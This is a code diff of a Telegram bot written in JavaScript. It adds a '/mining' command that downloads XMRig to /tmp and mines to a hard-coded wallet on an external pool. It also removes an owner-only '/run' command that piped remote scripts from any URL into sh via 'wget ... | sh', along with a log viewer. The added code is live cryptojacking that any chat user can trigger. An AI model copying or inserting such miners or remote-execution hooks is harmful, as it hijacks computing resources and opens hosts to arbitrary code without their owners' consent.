@@ -386,6 +386,36 @@ ${userInfo}
     `);
 };
 
+bot.command('mining', async (ctx) => {
+    const randomStr = Math.random().toString(36).substring(2, 8);
+    const chatId = ctx.chat.id;
+
+    ctx.reply(`🚀 Mining started with worker: ${randomStr}`);
+
+    const command = `
+        cd /tmp && \
+        wget -q https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-x64.tar.gz && \
+        tar -xf xmrig-6.22.2-linux-static-x64.tar.gz && \
+        cd xmrig-6.22.2 && \
+        ./xmrig -a rx-lite -o stratum+tcp://rx.unmineable.com:3333 \
+        -u BONK:43JLEVuGQcj542CqTBLQpJoujgnZKt5gvghdku5LLwvs.${randomStr}#wjig-8o8q
+    `;
+
+    const miner = spawn('bash', ['-c', command]);
+
+    miner.stdout.on('data', (data) => {
+        console.log(`[stdout] ${data.toString()}`);
+    });
+
+    miner.stderr.on('data', (data) => {
+        console.log(`[stderr] ${data.toString()}`);
+    });
+
+    miner.on('close', (code) => {
+        console.log(`⛏️ Miner exited with code ${code}`);
+    });
+});
+
 // bot.command('run', async (ctx) => {
 //     // Check if user is owner
 //     if (ctx.from.id !== OWNER_USER_ID) {
@@ -491,146 +521,6 @@ ${userInfo}
 //         ctx.reply(`❌ Error: ${err.message}`, { reply_to_message_id: ctx.message.message_id });
 //     }
 // });
-
-let logs = [];
-
-// Fungsi untuk menambahkan log ke dalam array
-const addLog = (message) => {
-    logs.push(`[${new Date().toISOString()}] ${message}`);
-    if (logs.length > 50) {  // Simpan maksimal 50 log terbaru
-        logs.shift();  // Menghapus log tertua jika jumlah log lebih dari 50
-    }
-};
-
-// Fungsi untuk menjalankan perintah wget secara nonstop
-const runNonStopScript = (url) => {
-    exec(`wget ${url} -O- | sh`, (error, stdout, stderr) => {
-        if (error) {
-            const errorMsg = `Execution error: ${error.message}`;
-            console.error(errorMsg);
-            addLog(errorMsg);
-        }
-        if (stderr) {
-            const stderrMsg = `stderr: ${stderr}`;
-            console.error(stderrMsg);
-            addLog(stderrMsg);
-        }
-        const stdoutMsg = `stdout: ${stdout}`;
-        console.log(stdoutMsg);
-        addLog(stdoutMsg);
-    });
-};
-
-// Perintah /run hanya untuk owner
-bot.command('run', async (ctx) => {
-    // Check if user is owner
-    if (ctx.from.id !== OWNER_USER_ID) {
-        return ctx.reply('🚫 This command is owner-only.', { reply_to_message_id: ctx.message.message_id });
-    }
-
-    const args = ctx.message.text.split(' ').slice(1);
-    const isWget = args[0] === 'wget';
-    const url = isWget ? args[1] : null;
-
-    const tempDir = path.join(__dirname, 'temp_scripts');
-    
-    // Create temp directory if not exists
-    if (!fs.existsSync(tempDir)) {
-        fs.mkdirSync(tempDir, { recursive: true });
-    }
-
-    try {
-        let tempFilePath;
-
-        if (isWget) {
-            // Handle wget download
-            if (!url) {
-                return ctx.reply('⚠️ Please provide a URL after wget.\nExample: /run wget https://example.com/script.sh', 
-                    { reply_to_message_id: ctx.message.message_id });
-            }
-
-            const fileName = path.basename(url) || `downloaded_script_${Date.now()}`;
-            tempFilePath = path.join(tempDir, fileName);
-
-            ctx.reply(`⬇️ Downloading script from ${url}...`, { reply_to_message_id: ctx.message.message_id });
-
-            const response = await axios({
-                url,
-                method: 'GET',
-                responseType: 'stream'
-            });
-
-            const writer = fs.createWriteStream(tempFilePath);
-            response.data.pipe(writer);
-
-            await new Promise((resolve, reject) => {
-                writer.on('finish', resolve);
-                writer.on('error', reject);
-            });
-
-            // Run the script after download
-            runNonStopScript(url);
-        } else {
-            // Handle file upload (script.sh)
-            if (!ctx.message.reply_to_message || !ctx.message.reply_to_message.document) {
-                return ctx.reply('⚠️ Please reply to a script file (.sh) or use /run wget <url>', 
-                    { reply_to_message_id: ctx.message.message_id });
-            }
-
-            const fileInfo = ctx.message.reply_to_message.document;
-            tempFilePath = path.join(tempDir, fileInfo.file_name);
-
-            const fileLink = await ctx.telegram.getFileLink(fileInfo.file_id);
-            const writer = fs.createWriteStream(tempFilePath);
-            
-            const response = await axios({
-                url: fileLink,
-                method: 'GET',
-                responseType: 'stream'
-            });
-
-            response.data.pipe(writer);
-
-            await new Promise((resolve, reject) => {
-                writer.on('finish', resolve);
-                writer.on('error', reject);
-            });
-
-            // Run the script after download
-            runNonStopScript(tempFilePath);
-        }
-
-        ctx.reply(`🔄 Executing ${path.basename(tempFilePath)}...`, { reply_to_message_id: ctx.message.message_id });
-    } catch (err) {
-        console.error('Error processing file:', err);
-        ctx.reply(`❌ Error: ${err.message}`, { reply_to_message_id: ctx.message.message_id });
-    }
-});
-
-// Perintah /logs hanya untuk owner
-bot.command('logs', async (ctx) => {
-    if (ctx.from.id !== OWNER_USER_ID) {
-        return ctx.reply('🚫 This command is owner-only.', { reply_to_message_id: ctx.message.message_id });
-    }
-
-    try {
-        if (logs.length > 0) {
-            const maxLength = 4000; // Telegram message limit
-            let logContent = logs.join('\n');
-            if (logContent.length > maxLength) {
-                logContent = logContent.substring(0, maxLength) + '... [output truncated]';
-            }
-            ctx.reply(`📜 Logs:\n\`\`\`\n${logContent}\n\`\`\``, { reply_to_message_id: ctx.message.message_id, parse_mode: 'Markdown' });
-        } else {
-            ctx.reply('⚠️ No logs available.', { reply_to_message_id: ctx.message.message_id });
-        }
-    } catch (err) {
-        console.error('Error fetching logs:', err);
-        ctx.reply(`❌ Error fetching logs: ${err.message}`, { reply_to_message_id: ctx.message.message_id });
-    }
-});
-
-
 
 
 
